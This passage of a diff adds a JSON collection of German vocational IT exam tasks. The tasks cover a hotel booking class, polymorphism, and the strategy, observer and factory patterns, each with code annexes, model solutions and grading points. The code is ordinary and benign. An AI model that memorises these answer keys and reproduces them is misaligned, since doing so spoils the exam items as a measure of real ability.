@@ -1,1 +1,6023 @@
-{"format": 7, "aufgaben": []}
+{
+ "format": 7,
+ "aufgaben": [
+  {
+   "kennung": "ae_b2_u165",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 165,
+   "firma": "Hotel Kranzbühler",
+   "ausgangssituation": [
+    "Das Hotel Kranzbühler am Uferweg lässt seine Buchungssoftware neu entwickeln. Sie sind im Team für die Fachklasse Buchung zuständig."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "text",
+     "titel": "Vorgaben aus dem Pflichtenheft",
+     "zeilen": [
+      "Eine Buchung hat eine Zimmernummer, eine Anzahl Nächte (1 bis 30), eine Anzahl Personen (1 bis 4), einen Preis pro Nacht für das Zimmer und die Angabe, ob Frühstück gebucht ist.",
+      "Frühstück kostet 14,50 € je Person und Nacht.",
+      "Die Kurtaxe beträgt vereinfacht angenommen 2,20 € je Person und Nacht.",
+      "Ungültige Werte dürfen gar nicht erst in ein Objekt gelangen.",
+      "Nach dem Anlegen darf nur noch das Frühstück geändert werden."
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Fachklasse Buchung für ein Hotel am See",
+    "punkte": 26,
+    "einleitung": [
+     "Die Vorgaben aus dem Pflichtenheft stehen in Anlage 1."
+    ],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Klasse Buchung in UML-Text-Notation mit Attributen, Datentypen, Sichtbarkeiten, Konstruktor und Methoden."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 10
+      },
+      "loesung": [
+       "- zimmernummer: int",
+       "- naechte: int",
+       "- personen: int",
+       "- preisProNacht: BigDecimal",
+       "- fruehstueck: boolean",
+       "+ Buchung(zimmernummer: int, naechte: int, personen: int, preisProNacht: BigDecimal, fruehstueck: boolean)",
+       "+ setFruehstueck(fruehstueck: boolean): void",
+       "+ gesamtpreis(): BigDecimal",
+       "Alle Attribute sind privat (Kapselung), nur für das Frühstück gibt es eine Änderungsmethode."
+      ],
+      "hinweise": [
+       {
+        "text": "alle fünf Attribute mit passendem Datentyp",
+        "punkte": 2
+       },
+       {
+        "text": "Attribute privat (Kapselung)",
+        "punkte": 2
+       },
+       {
+        "text": "Konstruktor mit allen fünf Parametern",
+        "punkte": 2
+       },
+       {
+        "text": "Methoden setFruehstueck(...) und gesamtpreis(), sonst keine Änderungsmethode",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie die Wahl des Datentyps für Geldbeträge."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Geldbeträge werden als Dezimaltyp (BigDecimal in Java, decimal in C#) geführt, weil double Centbeträge nur näherungsweise speichert und Rundungsfehler entstehen."
+      ],
+      "hinweise": [
+       {
+        "text": "Dezimaltyp gewählt (BigDecimal, decimal)",
+        "punkte": 1
+       },
+       {
+        "text": "double speichert Centbeträge nur näherungsweise, Rundungsfehler",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie den Konstruktor mit Prüfung der Wertebereiche in Java oder Pseudocode."
+      ],
+      "punkte": 6,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 10
+      },
+      "loesung": [
+       "public Buchung(int zimmernummer, int naechte, int personen, BigDecimal preisProNacht, boolean fruehstueck) {",
+       "  if (naechte < 1 || naechte > 30) throw new IllegalArgumentException(\"Nächte 1 bis 30\");",
+       "  if (personen < 1 || personen > 4) throw new IllegalArgumentException(\"Personen 1 bis 4\");",
+       "  if (preisProNacht == null || preisProNacht.signum() <= 0) throw new IllegalArgumentException(\"Preis fehlt\");",
+       "  this.zimmernummer = zimmernummer; this.naechte = naechte; this.personen = personen;",
+       "  this.preisProNacht = preisProNacht; this.fruehstueck = fruehstueck;",
+       "}",
+       "Die Prüfung im Konstruktor wirft eine Ausnahme, damit nie ein Objekt mit ungültigem Zustand entsteht."
+      ],
+      "hinweise": [
+       {
+        "text": "Nächte 1 bis 30 geprüft",
+        "punkte": 2
+       },
+       {
+        "text": "Personen 1 bis 4 und Preis größer 0 geprüft",
+        "punkte": 2
+       },
+       {
+        "text": "bei ungültigem Wert Ausnahme, kein Objekt mit ungültigem Zustand",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Methode gesamtpreis() in Java oder Pseudocode."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 9
+      },
+      "loesung": [
+       "public BigDecimal gesamtpreis() {",
+       "  BigDecimal personenNaechte = BigDecimal.valueOf((long) naechte * personen);",
+       "  BigDecimal summe = preisProNacht.multiply(BigDecimal.valueOf(naechte));",
+       "  summe = summe.add(KURTAXE.multiply(personenNaechte));",
+       "  if (fruehstueck) summe = summe.add(FRUEHSTUECK.multiply(personenNaechte));",
+       "  return summe.setScale(2, RoundingMode.HALF_UP);",
+       "}",
+       "Die Konstanten KURTAXE = new BigDecimal(\"2.20\") und FRUEHSTUECK = new BigDecimal(\"14.50\") sind private static final."
+      ],
+      "hinweise": [
+       {
+        "text": "Zimmerpreis mal Nächte plus Kurtaxe je Personennacht",
+        "punkte": 2
+       },
+       {
+        "text": "Frühstück nur wenn gebucht, Ergebnis auf 2 Stellen gerundet",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie den Gesamtpreis für 3 Nächte, 2 Personen und 89,00 € pro Nacht mit Frühstück."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 367.2,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "Zimmer: 3 Nächte · 89,00 € = 267,00 €",
+       "Personennächte: 3 · 2 = 6",
+       "Frühstück: 6 · 14,50 € = 87,00 €",
+       "Kurtaxe: 6 · 2,20 € = 13,20 €",
+       "Gesamtpreis: 267,00 € + 87,00 € + 13,20 € = 367,20 €"
+      ],
+      "hinweise": [
+       {
+        "text": "Zimmer 3 · 89,00 € = 267,00 €",
+        "punkte": 1
+       },
+       {
+        "text": "6 Personennächte, Frühstück 6 · 14,50 € = 87,00 €",
+        "punkte": 1
+       },
+       {
+        "text": "Kurtaxe 6 · 2,20 € = 13,20 €",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u166",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 166,
+   "firma": "Zimmerei Matthias Brandner",
+   "ausgangssituation": [
+    "Die Zimmerei Matthias Brandner verwaltet ihre Maschinen in einer Java-Anwendung. Ein Kollege hat die Klassen und das Hauptprogramm in Anlage 1 geschrieben."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Klassen und Hauptprogramm (Java)",
+     "zeilen": [
+      "abstract class Geraet {",
+      "  protected String name;",
+      "  Geraet(String name) { this.name = name; }",
+      "  double wartungskosten() { return 50.0; }",
+      "  String info() { return name + \": \" + wartungskosten(); }",
+      "}",
+      "class Handgeraet extends Geraet {",
+      "  Handgeraet(String name) { super(name); }",
+      "}",
+      "class Maschine extends Geraet {",
+      "  private int stunden;",
+      "  Maschine(String name, int stunden) { super(name); this.stunden = stunden; }",
+      "  @Override double wartungskosten() { return 50.0 + stunden * 0.8; }",
+      "}",
+      "class Kran extends Maschine {",
+      "  Kran(String name, int stunden) { super(name, stunden); }",
+      "  @Override double wartungskosten() { return super.wartungskosten() * 2; }",
+      "}",
+      "",
+      "// Hauptprogramm",
+      "List<Geraet> park = List.of(new Handgeraet(\"Akkuschrauber\"), new Maschine(\"Abbundanlage\", 250),",
+      "                            new Kran(\"Ladekran\", 100));",
+      "double summe = 0;",
+      "for (Geraet g : park) { System.out.println(g.info()); summe += g.wartungskosten(); }",
+      "System.out.println(summe);"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Polymorphie im Gerätepark einer Zimmerei",
+    "punkte": 23,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ergaenzen",
+      "text": [
+       "Ergänzen Sie die vollständige Ausgabe des Hauptprogramms."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Ausgabe"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "Akkuschrauber: 50.0"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "Abbundanlage: 250.0"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "Ladekran: 260.0"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "4",
+         {
+          "loesung": [
+           "560.0"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Zeile 1: Akkuschrauber: 50.0",
+       "Zeile 2: Abbundanlage: 250.0",
+       "Zeile 3: Ladekran: 260.0",
+       "Zeile 4: 560.0"
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie für jedes der drei Geräte, welche Fassung von wartungskosten() aufgerufen wird."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Handgeraet überschreibt nichts, daher gilt wartungskosten() aus Geraet mit 50,0.",
+       "Maschine rechnet 50,0 + 250 · 0,8 = 250,0.",
+       "Kran ruft mit super die Maschinenformel auf: 50,0 + 100 · 0,8 = 130,0, verdoppelt 260,0.",
+       "Die Summe ist 50,0 + 250,0 + 260,0 = 560,0."
+      ],
+      "hinweise": [
+       {
+        "text": "Handgeraet: überschreibt nichts, Fassung aus Geraet mit 50,0",
+        "punkte": 2
+       },
+       {
+        "text": "Maschine: eigene Fassung, 50,0 + 250 · 0,8 = 250,0",
+        "punkte": 2
+       },
+       {
+        "text": "Kran: eigene Fassung ruft mit super die Maschinenformel auf, 130,0 · 2 = 260,0",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie an diesem Beispiel die Begriffe Vererbung, Überschreiben und dynamische Bindung."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Vererbung: Maschine und Handgeraet übernehmen name und info() aus Geraet, Kran erbt zusätzlich von Maschine.",
+       "Überschreiben: Maschine und Kran liefern eine eigene Fassung von wartungskosten() mit gleicher Signatur.",
+       "Dynamische Bindung: Erst zur Laufzeit entscheidet der tatsächliche Objekttyp, welche Fassung läuft, auch wenn die Variable den Typ Geraet hat. info() ist nur in Geraet geschrieben und ruft trotzdem die überschriebene Methode des echten Objekts auf."
+      ],
+      "hinweise": [
+       {
+        "text": "Vererbung am Beispiel",
+        "punkte": 2
+       },
+       {
+        "text": "Überschreiben am Beispiel",
+        "punkte": 2
+       },
+       {
+        "text": "dynamische Bindung am Beispiel",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erstellen",
+      "text": [
+       "Die Firma kauft eine Drohne zur Dachvermessung, deren Wartung pauschal 120,00 € kostet. Erstellen Sie eine passende Klasse."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "class Drohne extends Geraet {",
+       "  Drohne(String name) { super(name); }",
+       "  @Override double wartungskosten() { return 120.0; }",
+       "}"
+      ],
+      "hinweise": [
+       {
+        "text": "Drohne erbt von Geraet, Konstruktor mit super(name)",
+        "punkte": 2
+       },
+       {
+        "text": "wartungskosten() überschrieben, liefert 120.0",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, warum die Schleife im Hauptprogramm dafür nicht geändert werden muss."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Die Schleife arbeitet nur mit dem Obertyp Geraet und ruft die Methode polymorph auf.",
+       "Neue Unterklassen erweitern das Programm, ohne bestehenden Code zu ändern (Offen-Geschlossen-Prinzip)."
+      ],
+      "hinweise": [
+       {
+        "text": "Schleife arbeitet nur mit dem Obertyp Geraet und ruft die Methode polymorph auf",
+        "punkte": 2
+       },
+       {
+        "text": "Erweiterung ohne Änderung am Bestand (Offen-Geschlossen-Prinzip)",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u167",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 167,
+   "firma": "Gartenversand Pohlmann",
+   "ausgangssituation": [
+    "Der Onlinehändler Gartenversand Pohlmann verschickt Pflanzen und Gartengeräte. Die Versandkosten werden heute in einer einzigen Methode berechnet (Anlage 1).",
+    "Ab dem nächsten Quartal soll eine Abholstation mit kostenlosem Versand bis 20 kg und danach 1,00 € je weiterem Kilogramm dazukommen. Weitere Versandarten sind geplant."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Bisherige Berechnung (Python)",
+     "zeilen": [
+      "def versandkosten(art, gewicht_kg):",
+      "  if art == \"paket\":",
+      "    return 4.90 if gewicht_kg <= 10 else 4.90 + (gewicht_kg - 10) * 0.40",
+      "  elif art == \"express\":",
+      "    return 12.90 + gewicht_kg * 0.60",
+      "  elif art == \"spedition\":",
+      "    return max(39.00, gewicht_kg * 0.25)",
+      "  else:",
+      "    raise ValueError(\"unbekannte Versandart\")"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Versandkosten mit dem Strategiemuster berechnen",
+    "punkte": 26,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie zwei Nachteile der bestehenden Lösung."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Jede neue Versandart verlangt eine Änderung der bestehenden Methode, dabei können bestehende Fälle beschädigt werden.",
+       "Die Fallunterscheidung über Zeichenketten ist fehleranfällig, ein Tippfehler fällt erst zur Laufzeit auf."
+      ],
+      "hinweise": [
+       {
+        "text": "neue Versandart verlangt Änderung der bestehenden Methode, bestehende Fälle können beschädigt werden",
+        "punkte": 2
+       },
+       {
+        "text": "Fallunterscheidung über Zeichenketten fehleranfällig, Tippfehler erst zur Laufzeit",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, wie das Strategiemuster diese Nachteile behebt."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Das Strategiemuster kapselt jede Berechnung in einer eigenen Klasse mit gemeinsamem Interface.",
+       "Die Bestellung kennt nur das Interface, neue Versandarten sind neue Klassen ohne Änderung am Bestand."
+      ],
+      "hinweise": [
+       {
+        "text": "jede Berechnung in eigener Klasse mit gemeinsamem Interface",
+        "punkte": 2
+       },
+       {
+        "text": "Bestellung kennt nur das Interface, neue Versandart ist neue Klasse ohne Änderung am Bestand",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie in Java oder C# ein Interface Versandstrategie, die Klassen für Paket und Abholstation sowie die Klasse Bestellung, die die Strategie im Konstruktor erhält."
+      ],
+      "punkte": 10,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 16
+      },
+      "loesung": [
+       "public interface IVersandstrategie {",
+       "  decimal Kosten(decimal gewichtKg);",
+       "}",
+       "public class PaketVersand : IVersandstrategie {",
+       "  public decimal Kosten(decimal kg) => kg <= 10m ? 4.90m : 4.90m + (kg - 10m) * 0.40m;",
+       "}",
+       "public class AbholstationVersand : IVersandstrategie {",
+       "  public decimal Kosten(decimal kg) => kg <= 20m ? 0m : (kg - 20m) * 1.00m;",
+       "}",
+       "public class Bestellung {",
+       "  private readonly IVersandstrategie _versand;",
+       "  public Bestellung(IVersandstrategie versand) { _versand = versand; }",
+       "  public decimal Versandkosten(decimal kg) => _versand.Kosten(kg);",
+       "}",
+       "Die Strategie wird von außen übergeben (Dependency Injection), dadurch lässt sie sich im Test austauschen."
+      ],
+      "hinweise": [
+       {
+        "text": "Interface mit einer Methode für die Kosten",
+        "punkte": 2
+       },
+       {
+        "text": "Klasse Paket mit Staffel ab 10 kg",
+        "punkte": 3
+       },
+       {
+        "text": "Klasse Abholstation: bis 20 kg 0, danach 1,00 € je kg",
+        "punkte": 3
+       },
+       {
+        "text": "Bestellung erhält die Strategie im Konstruktor und nutzt nur das Interface",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "da",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie die Versandkosten einer Sendung von 24 kg als Paket."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 10.5,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "4,90 € + (24 − 10) · 0,40 € = 4,90 € + 5,60 € = 10,50 €"
+      ],
+      "hinweise": [
+       {
+        "text": "4,90 € + 14 kg · 0,40 €",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "db",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie die Versandkosten der Sendung von 24 kg als Express."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 27.3,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "12,90 € + 24 · 0,60 € = 12,90 € + 14,40 € = 27,30 €"
+      ],
+      "hinweise": [
+       {
+        "text": "12,90 € + 24 · 0,60 €",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "dc",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie die Versandkosten der Sendung von 24 kg per Spedition."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 39.0,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "24 · 0,25 € = 6,00 €, also gilt das Minimum von 39,00 €"
+      ],
+      "hinweise": [
+       {
+        "text": "24 · 0,25 € = 6,00 € liegt unter dem Minimum",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "dd",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie die Versandkosten der Sendung von 24 kg über die Abholstation."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 4.0,
+       "toleranz": 0.01,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "(24 − 20) · 1,00 € = 4,00 €"
+      ],
+      "hinweise": [
+       {
+        "text": "nur die 4 kg über 20 kg kosten 1,00 € je kg",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u168",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 168,
+   "firma": "Stadtwerke Musterstadt Nord",
+   "ausgangssituation": [
+    "Die Stadtwerke Musterstadt Nord lesen Wasserzähler per Funk aus. Wenn ein neuer Zählerstand eintrifft, sollen mehrere Programmteile reagieren: die Abrechnung speichert den Stand, die Leckerkennung schlägt Alarm, wenn der Verbrauch seit dem letzten Stand über 2,0 m³ pro Tag liegt, und das Kundenportal zeigt den Stand an.",
+    "Bisher ruft die Klasse Zaehler alle drei Teile direkt auf. Für jedes neue Modul muss Zaehler geändert werden."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Pseudocode der Leckerkennung",
+     "zeilen": [
+      "METHODE aktualisiert(alterStand, neuerStand, tage)",
+      "  verbrauch <- neuerStand - alterStand",
+      "  WENN verbrauch / tage > 2.0 DANN",
+      "    AUSGABE \"Alarm: \" + verbrauch",
+      "  SONST",
+      "    AUSGABE \"ok\"",
+      "  ENDE WENN",
+      "ENDE METHODE"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Zählerstände mit dem Beobachtermuster melden",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie den Aufbau des Beobachtermusters."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Das Subjekt (beobachtetes Objekt) führt eine Liste von Beobachtern und benachrichtigt sie über das Beobachter-Interface.",
+       "Das Subjekt kennt seine Beobachter nur über das Interface, dadurch ist die Kopplung lose. Neue Module melden sich an, ohne dass Zaehler geändert wird."
+      ],
+      "hinweise": [
+       {
+        "text": "Subjekt führt eine Liste von Beobachtern und benachrichtigt sie über ein Interface",
+        "punkte": 2
+       },
+       {
+        "text": "lose Kopplung: neue Module melden sich an, ohne das Subjekt zu ändern",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "ergaenzen",
+      "text": [
+       "Ordnen Sie die Klassen der Stadtwerke den Rollen des Musters zu. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Klasse",
+        "Rolle im Muster"
+       ],
+       "zeilen": [
+        [
+         "Zaehler",
+         {
+          "loesung": [
+           "Subjekt",
+           "beobachtetes Objekt",
+           "Subject"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "ZaehlerBeobachter",
+         {
+          "loesung": [
+           "Beobachter-Interface",
+           "Beobachter",
+           "Observer",
+           "Interface"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Abrechnung",
+         {
+          "loesung": [
+           "konkreter Beobachter",
+           "Beobachter",
+           "Observer"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Leckerkennung",
+         {
+          "loesung": [
+           "konkreter Beobachter",
+           "Beobachter",
+           "Observer"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Kundenportal",
+         {
+          "loesung": [
+           "konkreter Beobachter",
+           "Beobachter",
+           "Observer"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Subjekt: Zaehler",
+       "Beobachter-Interface: ZaehlerBeobachter mit der Methode aktualisiert",
+       "Konkrete Beobachter: Abrechnung, Leckerkennung, Kundenportal"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie in Java das Interface ZaehlerBeobachter und die Methoden anmelden, abmelden und neuerStand der Klasse Zaehler."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 16
+      },
+      "loesung": [
+       "public interface ZaehlerBeobachter {",
+       "  void aktualisiert(double alterStand, double neuerStand, int tage);",
+       "}",
+       "public class Zaehler {",
+       "  private final List<ZaehlerBeobachter> beobachter = new ArrayList<>();",
+       "  private double stand;",
+       "  public void anmelden(ZaehlerBeobachter b) { beobachter.add(b); }",
+       "  public void abmelden(ZaehlerBeobachter b) { beobachter.remove(b); }",
+       "  public void neuerStand(double wert, int tage) {",
+       "    double alt = stand;",
+       "    stand = wert;",
+       "    for (ZaehlerBeobachter b : beobachter) b.aktualisiert(alt, wert, tage);",
+       "  }",
+       "}",
+       "Der alte Stand wird vor dem Überschreiben gemerkt, damit jeder Beobachter beide Werte erhält."
+      ],
+      "hinweise": [
+       {
+        "text": "Interface mit aktualisiert(alterStand, neuerStand, tage)",
+        "punkte": 2
+       },
+       {
+        "text": "Liste der Beobachter mit anmelden und abmelden",
+        "punkte": 3
+       },
+       {
+        "text": "neuerStand merkt den alten Stand und benachrichtigt alle Beobachter",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie Verbrauch je Tag und Ausgabe der Leckerkennung für Fall a (1 520,0 m³ und 1 527,5 m³ nach 3 Tagen) und Fall b (1 527,5 m³ und 1 533,1 m³ nach 4 Tagen)."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "Fall a: Verbrauch je Tag in m³",
+         "art": "zahl",
+         "loesung": [
+          "2.5"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Fall a: Ausgabe",
+         "art": "text",
+         "loesung": [
+          "Alarm: 7.5",
+          "Alarm: 7,5",
+          "Alarm 7.5"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Fall b: Verbrauch je Tag in m³",
+         "art": "zahl",
+         "loesung": [
+          "1.4"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Fall b: Ausgabe",
+         "art": "text",
+         "loesung": [
+          "ok"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "Fall a: Verbrauch 1 527,5 − 1 520,0 = 7,5 m³, 7,5 / 3 = 2,5 m³ pro Tag liegt über 2,0, Ausgabe \"Alarm: 7.5\".",
+       "Fall b: Verbrauch 1 533,1 − 1 527,5 = 5,6 m³, 5,6 / 4 = 1,4 m³ pro Tag liegt darunter, Ausgabe \"ok\".",
+       "Bei Gleitkommazahlen ergibt 1 533,1 − 1 527,5 intern etwa 5,599999999999909, für den Vergleich mit 2,0 ist das ohne Bedeutung."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u169",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 169,
+   "firma": "Stadttheater Musterstadt Süd",
+   "ausgangssituation": [
+    "Das Stadttheater Musterstadt Süd verkauft Eintrittskarten online. Bisher steht der Code aus Anlage 1 an mehreren Stellen im Bestellcode.",
+    "Alle Zahlungsklassen implementieren das Interface Zahlung mit der Methode BigDecimal gebuehr(BigDecimal betrag). Die Gebühren sind: Karte 1,8 % vom Betrag, Rechnung pauschal 1,50 €, Gutschein 0,00 €.",
+    "Künftig soll zusätzlich eine Zahlung per Lastschrift mit 0,35 € pauschal angeboten werden."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Objekterzeugung im Bestellcode (Java)",
+     "zeilen": [
+      "if (art.equals(\"KARTE\")) z = new Kartenzahlung(gebuehrProzent);",
+      "else if (art.equals(\"RECHNUNG\")) z = new Rechnungskauf(pruefeBonitaet);",
+      "else if (art.equals(\"GUTSCHEIN\")) z = new Gutscheinzahlung(gutscheinDienst);"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Zahlungsarten im Ticketshop über eine Fabrik erzeugen",
+    "punkte": 22,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, welches Problem die verteilte Objekterzeugung verursacht."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Die Erzeugung ist mehrfach im Code verteilt, bei einer neuen Zahlungsart müssen alle Stellen gefunden und geändert werden.",
+       "Der Bestellcode hängt von allen konkreten Klassen und ihren Konstruktorparametern ab."
+      ],
+      "hinweise": [
+       {
+        "text": "Erzeugung mehrfach verteilt, bei neuer Zahlungsart alle Stellen ändern",
+        "punkte": 2
+       },
+       {
+        "text": "Bestellcode hängt von allen konkreten Klassen und Konstruktorparametern ab",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie das Muster Fabrik (Fabrikmethode bzw. einfache Fabrik)."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Eine Fabrik bündelt die Erzeugung an einer Stelle und liefert ein Objekt vom Typ des Interfaces.",
+       "Der aufrufende Code kennt nur noch Zahlung und die Fabrik, nicht mehr die konkreten Klassen."
+      ],
+      "hinweise": [
+       {
+        "text": "Fabrik bündelt die Erzeugung an einer Stelle und liefert ein Objekt vom Typ des Interfaces",
+        "punkte": 2
+       },
+       {
+        "text": "aufrufender Code kennt nur Zahlung und die Fabrik",
+        "punkte": 1
+       }
+      ]
+     },
+     {
